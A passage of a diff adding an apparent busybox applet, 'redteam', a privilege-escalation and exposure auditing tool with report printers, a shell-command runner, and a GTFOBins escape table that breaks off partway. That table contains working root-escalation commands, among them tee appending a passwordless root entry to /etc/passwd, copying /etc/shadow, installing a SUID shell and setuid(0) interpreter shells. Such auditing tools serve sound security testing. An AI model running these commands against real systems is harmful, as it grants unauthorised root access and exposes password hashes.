@@ -1,0 +1,4075 @@
+diff --git a/miscutils/redteam.c b/miscutils/redteam.c
+index e69de29..676decf 100644
+--- a/miscutils/redteam.c
++++ b/miscutils/redteam.c
+@@ -0,0 +1,4070 @@
++/* vi: set sw=4 ts=4: */
++/*
++ * redteam - offensive posture engine for busybox.
++ *
++ * One binary that answers three questions on the box it runs on:
++ *   what can raise my privilege here (privesc),
++ *   what is misconfigured enough to become privilege (config),
++ *   what is reachable from the network without a credential (expose),
++ * and then PROVES the ones it can prove with the harmless half of the payload:
++ * a shell that prints its own euid, an O_WRONLY open, a unix-socket hello,
++ * a protocol handshake that answers without authentication.
++ *
++ * Read-only unless --prove is given. --prove never writes outside its own
++ * workdir, never persists, and never salts a config file: it opens, it
++ * handshakes, it asks the kernel what euid it got.
++ *
++ * Linux:  /proc, file capabilities, shadow, sudoers, systemd, cgroup v1/v2.
++ * macOS:  launchd, wheel/admin, SIP-aware paths, pkexec/sudo versions.
++ * FreeBSD: jail posture, periodic, securelevel.
++ * Windows: token privileges, unquoted service paths, AlwaysInstallElevated,
++ *          autologon secrets, writable service images.
++ *
++ * Licensed under GPLv2, see file LICENSE in this source tree.
++ */
++//config:config REDTEAM
++//config:	bool "redteam (privilege escalation, config abuse, exposure prover)"
++//config:	default y
++//config:	help
++//config:	  Offensive posture engine: SUID/SGID and capability enumeration
++//config:	  with GTFOBins mapping, sudo/cron/PATH/socket/NFS/unit escalation
++//config:	  paths, kernel-CVE matching, configuration-abuse auditing, and
++//config:	  network exposure probing with unauthenticated-service proofs.
++//config:	  Text, JSON or NDJSON; exits 3 when a finding is at or above
++//config:	  the --fail-on severity.
++
++//applet:IF_REDTEAM(APPLET(redteam, BB_DIR_USR_BIN, BB_SUID_DROP))
++
++//kbuild:lib-$(CONFIG_REDTEAM) += redteam.o
++
++//usage:#define redteam_trivial_usage
++//usage:       "[-JqpD] [-s SEV] [--only MODS] [--root DIR] MODE"
++//usage:#define redteam_full_usage "\n\n"
++//usage:       "Find, rank and prove privilege escalation, config abuse and exposure"
++//usage:     "\n"
++//usage:     "\n	recon		Identity, users, groups, kernel, services, mounts"
++//usage:     "\n	privesc		SUID/SGID, caps, sudo, pkexec, cron, PATH, sockets, NFS, units"
++//usage:     "\n	config		Permissions, sshd, secrets, daemons, sudoers, mounts"
++//usage:     "\n	expose		Network exposure (needs --hosts); unauth service proofs"
++//usage:     "\n	all		Every local module (default)"
++//usage:     "\n	chains		Copy-paste escalation chains from confirmed findings"
++//usage:     "\n"
++//usage:     "\n	-J,--json	JSON report"
++//usage:     "\n	-F,--format FMT	text (default), json, ndjson"
++//usage:     "\n	-q,--quiet	One line per finding"
++//usage:     "\n	-p,--prove	Verify findings (harmless half of the payload)"
++//usage:     "\n	-D,--deep	Wider directory and file coverage"
++//usage:     "\n	-s,--severity SEV	info, low, med, high, crit (default info)"
++//usage:     "\n	--fail-on SEV	Exit 3 at or above SEV (default high)"
++//usage:     "\n	--only LIST	Comma separated module subset, see -L"
++//usage:     "\n	-L,--list	List modules"
++//usage:     "\n	-o,--out FILE	Write the report to FILE instead of stdout"
++//usage:     "\n	--root DIR	Read local state from DIR (fixture / offline image)"
++//usage:     "\n	--hosts LIST	expose targets: host, a.b.c.d/nn, comma separated"
++//usage:     "\n	--ports LIST	expose ports: 22,2375,8000-8100"
++//usage:     "\n	--timeout MS	Connect and probe timeout (default 700)"
++//usage:     "\n	--rate N	Connects per second (default 20)"
++
++#include "libbb.h"
++#include "json_write.h"
++#include <dirent.h>
++#include <fcntl.h>
++#include <sys/time.h>
++#if !defined(_WIN32)
++# include <pwd.h>
++# include <grp.h>
++# include <sys/utsname.h>
++#endif
++
++#if defined(_WIN32)
++# include <winsock2.h>
++# include <ws2tcpip.h>
++# define lstat stat
++# define RT_POSIX 0
++#else
++# include <poll.h>
++# include <sys/socket.h>
++# include <sys/un.h>
++# include <sys/wait.h>
++# include <netinet/in.h>
++# include <arpa/inet.h>
++# include <netdb.h>
++# define RT_POSIX 1
++# if defined(__linux__)
++#  include <sys/xattr.h>
++# endif
++# if defined(__FreeBSD__)
++#  include <sys/param.h>
++#  include <sys/sysctl.h>
++# endif
++#endif
++
++#define RT_PATH_MAX 4096
++
++enum {
++	SEV_INFO = 0,
++	SEV_LOW,
++	SEV_MED,
++	SEV_HIGH,
++	SEV_CRIT,
++	SEV_NUM
++};
++
++enum {
++	ST_OPEN = 0,	/* found, not verified			*/
++	ST_CONFIRMED,	/* misconfiguration read and re-read	*/
++	ST_PROVEN,	/* payload executed, privileged evidence	*/
++	ST_REFUTED	/* looked real, verification said no	*/
++};
++
++struct finding {
++	unsigned sev;
++	unsigned state;
++	char *cat;
++	char *id;
++	char *title;
++	char *artifact;
++	char *evidence;
++	char *poc;
++	char *cwe;
++	char *attack;
++};
++
++static const char *const sev_names[SEV_NUM] = {
++	"INFO", "LOW", "MED", "HIGH", "CRIT"
++};
++static const char *const state_names[] = {
++	"OPEN", "CONFIRMED", "PROVEN", "REFUTED"
++};
++
++static struct finding *g_findings;
++static unsigned g_nfindings, g_capfindings;
++
++static FILE *g_out;
++static int g_json, g_ndjson, g_prove, g_quiet, g_deep;
++static unsigned g_minsev = SEV_INFO;
++static unsigned g_failon = SEV_HIGH;
++static const char *g_root;
++static const char *g_mode = "all";
++static unsigned g_to_ms = 700;
++static unsigned g_rate = 20;
++static unsigned g_probes;
++
++/* ------------------------------------------------------------------ */
++/* small utilities                                                     */
++/* ------------------------------------------------------------------ */
++
++static char *rt_vfmt(const char *fmt, va_list ap)
++{
++	va_list ap2;
++	int n;
++	char *s;
++
++	va_copy(ap2, ap);
++	n = vsnprintf(NULL, 0, fmt, ap2);
++	va_end(ap2);
++	if (n < 0)
++		return xstrdup("");
++	s = xmalloc((size_t)n + 1);
++	vsnprintf(s, (size_t)n + 1, fmt, ap);
++	return s;
++}
++
++static char *rt_fmt(const char *fmt, ...) __attribute__((format(printf, 1, 2)));
++static char *rt_fmt(const char *fmt, ...)
++{
++	va_list ap;
++	char *s;
++
++	va_start(ap, fmt);
++	s = rt_vfmt(fmt, ap);
++	va_end(ap);
++	return s;
++}
++
++static unsigned rt_euid(void)
++{
++#if RT_POSIX
++	return (unsigned)geteuid();
++#else
++	return 0;
++#endif
++}
++
++static const char *rt_platform(void)
++{
++#if defined(_WIN32)
++	return "windows";
++#elif defined(__APPLE__)
++	return "darwin";
++#elif defined(__FreeBSD__)
++	return "freebsd";
++#elif defined(__linux__)
++	return "linux";
++#else
++	return "unknown";
++#endif
++}
++
++static const char *rt_host(void)
++{
++	static char h[256];
++
++	if (h[0])
++		return h;
++	if (gethostname(h, sizeof(h) - 1) != 0)
++		safe_strncpy(h, "unknown", sizeof(h));
++	h[sizeof(h) - 1] = '\0';
++	return h;
++}
++
++static unsigned rt_sev_by_name(const char *name)
++{
++	unsigned i;
++
++	for (i = 0; i < SEV_NUM; i++)
++		if (strcasecmp(name, sev_names[i]) == 0)
++			return i;
++	bb_error_msg_and_die("unknown severity '%s'", name);
++}
++
++/* Every local path goes through here so --root can point the whole engine at
++ * a fixture tree or a mounted image without touching the host. */
++static char *rt_rp(const char *path)
++{
++	if (!g_root || path[0] != '/')
++		return xstrdup(path);
++	return xasprintf("%s%s", g_root, path);
++}
++
++/* An offline image has no $HOME of its own: --root is the whole filesystem,
++ * so the caller's home directory is the root itself. */
++static char *rt_home(void)
++{
++	const char *h;
++
++	if (g_root)
++		return xstrdup(g_root);
++	h = getenv("HOME");
++	return xstrdup(h ? h : "");
++}
++
++/* Read a bounded, regular file. Refuses FIFOs, devices and sockets: a path
++ * chosen by the tree under inspection must never be able to block the engine. */
++static char *rt_read(const char *path, size_t max)
++{
++	int fd;
++	struct stat st;
++	char *buf;
++	size_t len = 0;
++
++	fd = open(path, O_RDONLY | O_NONBLOCK);
++	if (fd < 0)
++		return NULL;
++	if (fstat(fd, &st) != 0 || !S_ISREG(st.st_mode)) {
++		close(fd);
++		return NULL;
++	}
++	buf = xmalloc(max + 1);
++	for (;;) {
++		ssize_t r;
++
++		if (len >= max)
++			break;
++		r = read(fd, buf + len, max - len);
++		if (r <= 0)
++			break;
++		len += (size_t)r;
++	}
++	close(fd);
++	buf[len] = '\0';
++	return buf;
++}
++
++static int rt_exists(const char *path)
++{
++	struct stat st;
++
++	return lstat(path, &st) == 0;
++}
++
++static int rt_isdir(const char *path)
++{
++	struct stat st;
++
++	return stat(path, &st) == 0 && S_ISDIR(st.st_mode);
++}
++
++static void rt_mode_str(mode_t m, char out[11])
++{
++	static const char rwx[] = "rwx";
++	unsigned i;
++
++	out[0] = S_ISDIR(m) ? 'd' : (S_ISLNK(m) ? 'l' : '-');
++	for (i = 0; i < 9; i++)
++		out[i + 1] = (m & (mode_t)(0400u >> i)) ? rwx[i % 3] : '-';
++	if (m & S_ISUID)
++		out[3] = (m & S_IXUSR) ? 's' : 'S';
++	if (m & S_ISGID)
++		out[6] = (m & S_IXGRP) ? 's' : 'S';
++	if (m & S_ISVTX)
++		out[9] = (m & S_IXOTH) ? 't' : 'T';
++	out[10] = '\0';
++}
++
++/* Can the *current* identity write this file? Root can write what the mode
++ * says root can write; a non-root caller asks access(2), which is what a
++ * payload would ask. */
++static int rt_writable(const char *path)
++{
++	struct stat st;
++
++	if (lstat(path, &st) != 0 || !S_ISREG(st.st_mode))
++		return 0;
++	if (rt_euid() == 0)
++		return (st.st_mode & S_IWUSR) != 0;
++	return access(path, W_OK) == 0;
++}
++
++/* Prove writability without mutating: open for writing and close. */
++static int rt_prove_writable(const char *path)
++{
++	int fd;
++
++	if (!g_prove)
++		return 0;
++	fd = open(path, O_WRONLY | O_NONBLOCK);
++	if (fd < 0)
++		return 0;
++	close(fd);
++	return 1;
++}
++
++static int rt_dir_writable(const char *path)
++{
++	struct stat st;
++
++	if (stat(path, &st) != 0 || !S_ISDIR(st.st_mode))
++		return 0;
++	if (rt_euid() == 0)
++		return (st.st_mode & S_IWUSR) != 0;
++	return access(path, W_OK | X_OK) == 0;
++}
++
++static char *rt_sq(const char *s)
++{
++	size_t n = 3;
++	const char *p;
++	char *out, *q;
++
++	for (p = s; *p; p++)
++		n += (*p == '\'') ? 4 : 1;
++	out = xmalloc(n);
++	q = out;
++	*q++ = '\'';
++	for (p = s; *p; p++) {
++		if (*p == '\'') {
++			memcpy(q, "'\\''", 4);
++			q += 4;
++		} else
++			*q++ = *p;
++	}
++	*q++ = '\'';
++	*q = '\0';
++	return out;
++}
++
++#if RT_POSIX
++/*
++ * Run CMD through sh -c, capture stdout+stderr, honour a deadline.
++ * 1 = completed, 0 = deadline hit (output still returned), -1 = spawn failed.
++ * The child runs in its own process group so a timeout kills its children too.
++ */
++static int rt_probe(const char *cmd, char **out, unsigned timeout_ms)
++{
++	int fds[2];
++	pid_t pid;
++	char *buf;
++	size_t len = 0, cap = 1024;
++	unsigned long long deadline;
++	int timedout = 0;
++
++	*out = xstrdup("");
++	if (pipe(fds) != 0)
++		return -1;
++	pid = fork();
++	if (pid < 0) {
++		close(fds[0]);
++		close(fds[1]);
++		return -1;
++	}
++	if (pid == 0) {
++		setpgid(0, 0);
++		close(fds[0]);
++		xmove_fd(fds[1], STDOUT_FILENO);
++		dup2(STDOUT_FILENO, STDERR_FILENO);
++		signal(SIGPIPE, SIG_DFL);
++		execl("/bin/sh", "sh", "-c", cmd, (char *)NULL);
++		_exit(127);
++	}
++	close(fds[1]);
++	fcntl(fds[0], F_SETFL, O_NONBLOCK);
++	buf = xmalloc(cap);
++	deadline = monotonic_ms() + timeout_ms;
++	for (;;) {
++		struct pollfd pfd;
++		unsigned long long now;
++		ssize_t r;
++		int pr;
++
++		now = monotonic_ms();
++		if (now >= deadline) {
++			timedout = 1;
++			break;
++		}
++		pfd.fd = fds[0];
++		pfd.events = POLLIN;
++		pfd.revents = 0;
++		pr = poll(&pfd, 1, (int)(deadline - now));
++		if (pr < 0) {
++			if (errno == EINTR)
++				continue;
++			break;
++		}
++		if (pr == 0) {
++			timedout = 1;
++			break;
++		}
++		if (len + 512 > cap) {
++			cap = cap * 2 + 512;
++			if (cap > (1u << 20))
++				break;
++			buf = xrealloc(buf, cap);
++		}
++		r = read(fds[0], buf + len, cap - len - 1);
++		if (r > 0) {
++			len += (size_t)r;
++			continue;
++		}
++		if (r == 0)
++			break;
++		if (errno == EAGAIN || errno == EINTR)
++			continue;
++		break;
++	}
++	close(fds[0]);
++	if (timedout) {
++		kill(-pid, SIGKILL);
++		kill(pid, SIGKILL);
++	}
++	{
++		int status;
++		unsigned long long grace = monotonic_ms() + 2000;
++
++		for (;;) {
++			pid_t w = waitpid(pid, &status, WNOHANG);
++
++			if (w == pid || w < 0)
++				break;
++			if (monotonic_ms() > grace) {
++				kill(pid, SIGKILL);
++				waitpid(pid, &status, 0);
++				break;
++			}
++			usleep(1000);
++		}
++	}
++	buf[len] = '\0';
++	free(*out);
++	*out = buf;
++	g_probes++;
++	return timedout ? 0 : 1;
++}
++#else
++static int rt_probe(const char *cmd, char **out, unsigned timeout_ms)
++{
++	FILE *fp;
++	char *buf;
++	size_t len = 0, cap = 1024;
++
++	(void)timeout_ms;
++	fp = popen(cmd, "r");
++	if (!fp) {
++		*out = xstrdup("");
++		return -1;
++	}
++	buf = xmalloc(cap);
++	for (;;) {
++		size_t r;
++
++		if (len + 256 > cap) {
++			cap = cap * 2 + 256;
++			buf = xrealloc(buf, cap);
++		}
++		r = fread(buf + len, 1, cap - len - 1, fp);
++		len += r;
++		if (r == 0 || len > 65536)
++			break;
++	}
++	buf[len] = '\0';
++	pclose(fp);
++	*out = buf;
++	g_probes++;
++	return 1;
++}
++#endif
++
++/* Does BUF contain NEEDLE as a whole word/line fragment (case sensitive)? */
++static int rt_has(const char *buf, const char *needle)
++{
++	return buf && strstr(buf, needle) != NULL;
++}
++
++#if RT_POSIX
++typedef void (*rt_walk_cb)(const char *path, const struct stat *st, void *ud);
++
++/* Depth-limited, symlink-following-free walk. BUDGET bounds the file count so
++ * a scan of / never turns the engine into a denial of service on itself. */
++static void rt_walk(const char *dir, int depth, rt_walk_cb cb, void *ud,
++		unsigned *budget)
++{
++	DIR *d;
++	struct dirent *de;
++
++	if (!budget || *budget == 0)
++		return;
++	d = opendir(dir);
++	if (!d)
++		return;
++	while ((de = readdir(d)) != NULL) {
++		char *p;
++		struct stat st;
++
++		if (de->d_name[0] == '.'
++		 && (de->d_name[1] == '\0'
++		     || (de->d_name[1] == '.' && de->d_name[2] == '\0')))
++			continue;
++		p = xasprintf("%s/%s", dir, de->d_name);
++		if (lstat(p, &st) == 0) {
++			if (*budget)
++				(*budget)--;
++			if (S_ISDIR(st.st_mode)) {
++				if (depth > 0)
++					rt_walk(p, depth - 1, cb, ud, budget);
++			} else
++				cb(p, &st, ud);
++		}
++		free(p);
++		if (*budget == 0)
++			break;
++	}
++	closedir(d);
++}
++#endif
++
++/* ------------------------------------------------------------------ */
++/* findings                                                            */
++/* ------------------------------------------------------------------ */
++
++/* One line, bounded: evidence that carries a file's worth of text must not
++ * turn one finding into a screenful. */
++static char *rt_oneline(const char *s, size_t max)
++{
++	char *d = xstrdup(s ? s : "");
++	char *p;
++
++	if (strlen(d) > max)
++		d[max] = '\0';
++	for (p = d; *p; p++)
++		if (*p == '\n' || *p == '\r' || *p == '\t')
++			*p = ' ';
++	return d;
++}
++
++static struct finding *rt_add(unsigned sev, unsigned state, const char *cat,
++		const char *id, const char *artifact, const char *title,
++		const char *cwe, const char *attack,
++		const char *evidence, const char *poc)
++{
++	struct finding *f;
++	unsigned i;
++
++	if (sev < g_minsev)
++		return NULL;
++	for (i = 0; i < g_nfindings; i++) {
++		f = &g_findings[i];
++		if (strcmp(f->id, id) != 0)
++			continue;
++		if (strcmp(f->artifact, artifact ? artifact : "") != 0)
++			continue;
++		if (sev > f->sev)
++			f->sev = sev;
++		if (state > f->state && state <= ST_PROVEN)
++			f->state = state;
++		if (evidence && strlen(evidence) > strlen(f->evidence)) {
++			free(f->evidence);
++			f->evidence = rt_oneline(evidence, 400);
++		}
++		if (poc && !f->poc[0]) {
++			free(f->poc);
++			f->poc = rt_oneline(poc, 400);
++		}
++		return f;
++	}
++	if (g_nfindings >= g_capfindings) {
++		g_capfindings = g_capfindings ? g_capfindings * 2 : 48;
++		g_findings = xrealloc(g_findings, g_capfindings * sizeof(g_findings[0]));
++	}
++	f = &g_findings[g_nfindings++];
++	f->sev = sev;
++	f->state = state;
++	f->cat = xstrdup(cat);
++	f->id = xstrdup(id);
++	f->title = rt_oneline(title, 240);
++	f->artifact = rt_oneline(artifact ? artifact : "", 500);
++	f->evidence = rt_oneline(evidence ? evidence : "", 400);
++	f->poc = rt_oneline(poc ? poc : "", 400);
++	f->cwe = xstrdup(cwe ? cwe : "");
++	f->attack = xstrdup(attack ? attack : "");
++	return f;
++}
++
++static int rt_cmp_findings(const void *a, const void *b)
++{
++	const struct finding *x = a, *y = b;
++	int r;
++
++	if (x->sev != y->sev)
++		return (int)y->sev - (int)x->sev;
++	r = strcmp(x->cat, y->cat);
++	if (r)
++		return r;
++	r = strcmp(x->id, y->id);
++	if (r)
++		return r;
++	return strcmp(x->artifact, y->artifact);
++}
++
++static unsigned rt_maxsev(void)
++{
++	unsigned i, m = SEV_INFO;
++
++	for (i = 0; i < g_nfindings; i++)
++		if (g_findings[i].sev > m)
++			m = g_findings[i].sev;
++	return m;
++}
++
++static void rt_print_json(void)
++{
++	unsigned i, c[SEV_NUM] = { 0, 0, 0, 0, 0 };
++
++	for (i = 0; i < g_nfindings; i++)
++		c[g_findings[i].sev]++;
++	fputs("{\"schema\":1,\"tool\":\"redteam\",\"version\":\"" BB_VER "\",\"mode\":", g_out);
++	bb_json_write_str(g_out, g_mode);
++	fprintf(g_out, ",\"platform\":\"%s\",\"host\":", rt_platform());
++	bb_json_write_str(g_out, rt_host());
++	fprintf(g_out, ",\"euid\":%u,\"root\":%s,\"prove\":%s,\"deep\":%s,\"probes\":%u,"
++			"\"findings\":[",
++			rt_euid(), rt_euid() == 0 ? "true" : "false",
++			g_prove ? "true" : "false", g_deep ? "true" : "false", g_probes);
++	for (i = 0; i < g_nfindings; i++) {
++		const struct finding *f = &g_findings[i];
++
++		if (i)
++			putc(',', g_out);
++		fputs("{\"id\":", g_out);
++		bb_json_write_str(g_out, f->id);
++		fputs(",\"category\":", g_out);
++		bb_json_write_str(g_out, f->cat);
++		fprintf(g_out, ",\"severity\":\"%s\",\"severity_num\":%u,\"state\":\"%s\",\"title\":",
++				sev_names[f->sev], f->sev, state_names[f->state]);
++		bb_json_write_str(g_out, f->title);
++		fputs(",\"artifact\":", g_out);
++		bb_json_write_str_or_null(g_out, f->artifact[0] ? f->artifact : NULL);
++		fputs(",\"evidence\":", g_out);
++		bb_json_write_str_or_null(g_out, f->evidence[0] ? f->evidence : NULL);
++		fputs(",\"poc\":", g_out);
++		bb_json_write_str_or_null(g_out, f->poc[0] ? f->poc : NULL);
++		fputs(",\"cwe\":", g_out);
++		bb_json_write_str_or_null(g_out, f->cwe[0] ? f->cwe : NULL);
++		fputs(",\"attack\":", g_out);
++		bb_json_write_str_or_null(g_out, f->attack[0] ? f->attack : NULL);
++		putc('}', g_out);
++	}
++	fprintf(g_out, "],\"counts\":{\"crit\":%u,\"high\":%u,\"med\":%u,\"low\":%u,\"info\":%u},"
++			"\"count\":%u,\"max_severity\":\"%s\"}\n",
++			c[SEV_CRIT], c[SEV_HIGH], c[SEV_MED], c[SEV_LOW], c[SEV_INFO],
++			g_nfindings, sev_names[rt_maxsev()]);
++}
++
++static void rt_print_ndjson(void)
++{
++	unsigned i;
++
++	for (i = 0; i < g_nfindings; i++) {
++		const struct finding *f = &g_findings[i];
++
++		fputs("{\"id\":", g_out);
++		bb_json_write_str(g_out, f->id);
++		fputs(",\"category\":", g_out);
++		bb_json_write_str(g_out, f->cat);
++		fprintf(g_out, ",\"severity\":\"%s\",\"severity_num\":%u,\"state\":\"%s\",\"title\":",
++				sev_names[f->sev], f->sev, state_names[f->state]);
++		bb_json_write_str(g_out, f->title);
++		fputs(",\"artifact\":", g_out);
++		bb_json_write_str_or_null(g_out, f->artifact[0] ? f->artifact : NULL);
++		fputs(",\"evidence\":", g_out);
++		bb_json_write_str_or_null(g_out, f->evidence[0] ? f->evidence : NULL);
++		fputs(",\"poc\":", g_out);
++		bb_json_write_str_or_null(g_out, f->poc[0] ? f->poc : NULL);
++		fputs(",\"cwe\":", g_out);
++		bb_json_write_str_or_null(g_out, f->cwe[0] ? f->cwe : NULL);
++		fputs(",\"attack\":", g_out);
++		bb_json_write_str_or_null(g_out, f->attack[0] ? f->attack : NULL);
++		fputs("}\n", g_out);
++	}
++}
++
++static void rt_print_text(void)
++{
++	unsigned i, c[SEV_NUM] = { 0, 0, 0, 0, 0 };
++
++	for (i = 0; i < g_nfindings; i++)
++		c[g_findings[i].sev]++;
++	if (!g_quiet) {
++		fprintf(g_out, "redteam " BB_VER " mode=%s platform=%s host=%s euid=%u root=%s "
++				"prove=%s probes=%u findings=%u crit=%u high=%u med=%u low=%u info=%u\n",
++				g_mode, rt_platform(), rt_host(), rt_euid(),
++				rt_euid() == 0 ? "yes" : "no", g_prove ? "yes" : "no", g_probes,
++				g_nfindings, c[SEV_CRIT], c[SEV_HIGH], c[SEV_MED],
++				c[SEV_LOW], c[SEV_INFO]);
++	}
++	for (i = 0; i < g_nfindings; i++) {
++		const struct finding *f = &g_findings[i];
++
++		fprintf(g_out, "sev=%s cat=%s id=%s state=%s", sev_names[f->sev], f->cat,
++				f->id, state_names[f->state]);
++		if (f->cwe[0])
++			fprintf(g_out, " cwe=%s", f->cwe);
++		if (f->attack[0])
++			fprintf(g_out, " attack=%s", f->attack);
++		if (f->artifact[0])
++			fprintf(g_out, " artifact=%s", f->artifact);
++		putc('\n', g_out);
++		if (g_quiet)
++			continue;
++		fprintf(g_out, "  title:    %s\n", f->title);
++		if (f->evidence[0])
++			fprintf(g_out, "  evidence: %s\n", f->evidence);
++		if (f->poc[0])
++			fprintf(g_out, "  poc:      %s\n", f->poc);
++	}
++}
++
++/* ------------------------------------------------------------------ */
++/* SUID / SGID and GTFOBins                                            */
++/* ------------------------------------------------------------------ */
++
++/* Logical path with any --root prefix stripped, for human reports. */
++static const char *rt_unroot(const char *p)
++{
++	if (g_root && is_prefixed_with(p, g_root))
++		return p + strlen(g_root);
++	return p;
++}
++
++static const char *rt_base(const char *p)
++{
++	const char *s = strrchr(p, '/');
++
++	return s ? s + 1 : p;
++}
++
++static int rt_uid_is_root(const char *out)
++{
++	const char *p;
++
++	if (!out)
++		return 0;
++	if (strstr(out, "RT_UID=0") != NULL)
++		return 1;
++	for (p = out; p && *p; p = strchr(p, '\n') ? strchr(p, '\n') + 1 : NULL) {
++		if (p[0] == '0' && (p[1] == '\n' || p[1] == '\0' || p[1] == '\r'))
++			return 1;
++	}
++	return 0;
++}
++
++/*
++ * A GTFOBins escape: how a SUID binary hands back an euid-0 context.
++ * PROBE is the harmless half - it prints the euid the binary is running with
++ * and nothing else. POC is the command an operator would actually run.
++ * READPROOF entries only read a file (via a pipe, so the read happens with the
++ * binary's euid) and prove DAC override instead of euid inheritance.
++ */
++struct escape {
++	const char *name;
++	unsigned sev;
++	const char *probe;
++	const char *poc;
++	const char *note;
++	unsigned char readproof;
++};
++
++static const struct escape escapes[] = {
++	{ "sh",     SEV_CRIT, "%s -p -c 'echo RT_UID=$(id -u)'", "%s -p", "POSIX shell: -p keeps euid 0", 0 },
++	{ "bash",   SEV_CRIT, "%s -p -c 'echo RT_UID=$(id -u)'", "%s -p", "bash: -p keeps euid 0", 0 },
++	{ "dash",   SEV_CRIT, "%s -p -c 'echo RT_UID=$(id -u)'", "%s -p", "dash: -p keeps euid 0", 0 },
++	{ "ash",    SEV_CRIT, "%s -p -c 'echo RT_UID=$(id -u)'", "%s -p", "ash: -p keeps euid 0", 0 },
++	{ "ksh",    SEV_CRIT, "%s -p -c 'echo RT_UID=$(id -u)'", "%s -p", "ksh: -p keeps euid 0", 0 },
++	{ "zsh",    SEV_CRIT, "%s -p -c 'echo RT_UID=$(id -u)'", "%s -p", "zsh: -p keeps euid 0", 0 },
++	{ "mksh",   SEV_CRIT, "%s -p -c 'echo RT_UID=$(id -u)'", "%s -p", "mksh: -p keeps euid 0", 0 },
++	{ "busybox",SEV_CRIT, "%s sh -p -c 'echo RT_UID=$(id -u)'", "%s sh -p", "busybox sh: -p keeps euid 0", 0 },
++	{ "env",    SEV_CRIT, "%s /bin/sh -p -c 'echo RT_UID=$(id -u)'", "%s /bin/sh -p", "env: execs a child that inherits euid 0", 0 },
++	{ "nice",   SEV_CRIT, "%s /bin/sh -p -c 'echo RT_UID=$(id -u)'", "%s /bin/sh -p", "nice: execs a child that inherits euid 0", 0 },
++	{ "ionice", SEV_CRIT, "%s /bin/sh -p -c 'echo RT_UID=$(id -u)'", "%s /bin/sh -p", "ionice: execs a child that inherits euid 0", 0 },
++	{ "timeout",SEV_CRIT, "%s 5 /bin/sh -p -c 'echo RT_UID=$(id -u)'", "%s 5 /bin/sh -p", "timeout: execs a child that inherits euid 0", 0 },
++	{ "nohup",  SEV_CRIT, "%s /bin/sh -p -c 'echo RT_UID=$(id -u)'", "%s /bin/sh -p", "nohup: execs a child that inherits euid 0", 0 },
++	{ "setsid", SEV_CRIT, "%s /bin/sh -p -c 'echo RT_UID=$(id -u)'", "%s /bin/sh -p", "setsid: execs a child that inherits euid 0", 0 },
++	{ "find",   SEV_CRIT, "%s . -maxdepth 1 -exec /bin/sh -p -c 'echo RT_UID=$(id -u)' ';' -quit",
++			"%s . -maxdepth 1 -exec /bin/sh -p ';' -quit", "find: -exec runs a child with euid 0", 0 },
++	{ "awk",    SEV_CRIT, "%s 'BEGIN{system(\"id -u\")}'", "%s 'BEGIN{system(\"/bin/sh -p\")}'",
++			"awk: system() runs with euid 0", 0 },
++	{ "gawk",   SEV_CRIT, "%s 'BEGIN{system(\"id -u\")}'", "%s 'BEGIN{system(\"/bin/sh -p\")}'",
++			"gawk: system() runs with euid 0", 0 },
++	{ "mawk",   SEV_CRIT, "%s 'BEGIN{system(\"id -u\")}'", "%s 'BEGIN{system(\"/bin/sh -p\")}'",
++			"mawk: system() runs with euid 0", 0 },
++	{ "nawk",   SEV_CRIT, "%s 'BEGIN{system(\"id -u\")}'", "%s 'BEGIN{system(\"/bin/sh -p\")}'",
++			"nawk: system() runs with euid 0", 0 },
++	{ "perl",   SEV_CRIT, "%s -e 'print \"RT_UID=\", $>, \"\\n\"'", "%s -e 'exec \"/bin/sh\";'",
++			"perl: $> is the euid; exec keeps it", 0 },
++	{ "python", SEV_CRIT, "%s -c 'import os;print(\"RT_UID=%d\" % os.geteuid())'",
++			"%s -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'", "python: os.geteuid is 0", 0 },
++	{ "python2",SEV_CRIT, "%s -c 'import os;print(\"RT_UID=%d\" % os.geteuid())'",
++			"%s -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'", "python2: os.geteuid is 0", 0 },
++	{ "python3",SEV_CRIT, "%s -c 'import os;print(\"RT_UID=%d\" % os.geteuid())'",
++			"%s -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'", "python3: os.geteuid is 0", 0 },
++	{ "ruby",   SEV_CRIT, "%s -e 'puts \"RT_UID=#{Process.euid}\"'", "%s -e 'Process::Sys.setuid(0);exec \"/bin/sh\"'",
++			"ruby: Process.euid is 0", 0 },
++	{ "php",    SEV_CRIT, "%s -r 'echo \"RT_UID=\", posix_geteuid(), \"\\n\";'",
++			"%s -r 'posix_setuid(0);system(\"/bin/sh\");'", "php: posix_geteuid is 0", 0 },
++	{ "node",   SEV_CRIT, "%s -e 'console.log(\"RT_UID=\"+process.geteuid())'",
++			"%s -e 'process.setuid(0);require(\"child_process\").spawn(\"/bin/sh\",{stdio:\"inherit\"})'",
++			"node: process.geteuid is 0", 0 },
++	{ "lua",    SEV_HIGH, NULL, "%s -e 'os.execute(\"/bin/sh -p\")'", "lua: os.execute keeps euid 0", 0 },
++	{ "vim",    SEV_HIGH, NULL, "%s -es -u NONE -c ':!sh -p' -c q", "vim: :! inherits euid 0", 0 },
++	{ "vi",     SEV_HIGH, NULL, "%s -es -u NONE -c ':!sh -p' -c q", "vi: :! inherits euid 0", 0 },
++	{ "nvim",   SEV_HIGH, NULL, "%s -es -u NONE -c ':!sh -p' -c q", "nvim: :! inherits euid 0", 0 },
++	{ "less",   SEV_HIGH, NULL, "%s /etc/passwd then !sh -p", "less: !shell inherits euid 0", 0 },
++	{ "more",   SEV_HIGH, NULL, "%s /etc/passwd then !sh -p", "more: !shell inherits euid 0", 0 },
++	{ "man",    SEV_HIGH, NULL, "%s man then !sh -p", "man: !shell inherits euid 0", 0 },
++	{ "ed",     SEV_HIGH, NULL, "%s then !sh -p", "ed: !shell inherits euid 0", 0 },
++	{ "nano",   SEV_HIGH, NULL, "%s then ^R^X sh -p", "nano: command execution keeps euid 0", 0 },
++	{ "emacs",  SEV_HIGH, NULL, "%s --eval '(shell-command \"/bin/sh -p\")'", "emacs: shell-command keeps euid 0", 0 },
++	{ "tee",    SEV_CRIT, NULL, "echo root::0:0:root:/root:/bin/sh | %s -a /etc/passwd",
++			"tee: -a writes /etc/passwd with euid 0", 0 },
++	{ "cp",     SEV_CRIT, NULL, "%s /etc/shadow /tmp/shadow.$$ && cat /tmp/shadow.$$",
++			"cp: reads any file with euid 0", 0 },
++	{ "mv",     SEV_CRIT, NULL, "%s /etc/passwd /etc/passwd.bak && %s /tmp/passwd /etc/passwd",
++			"mv: replaces files with euid 0", 0 },
++	{ "install",SEV_CRIT, NULL, "%s -m 4755 /bin/sh /tmp/sh", "install: copies a SUID shell with euid 0", 0 },
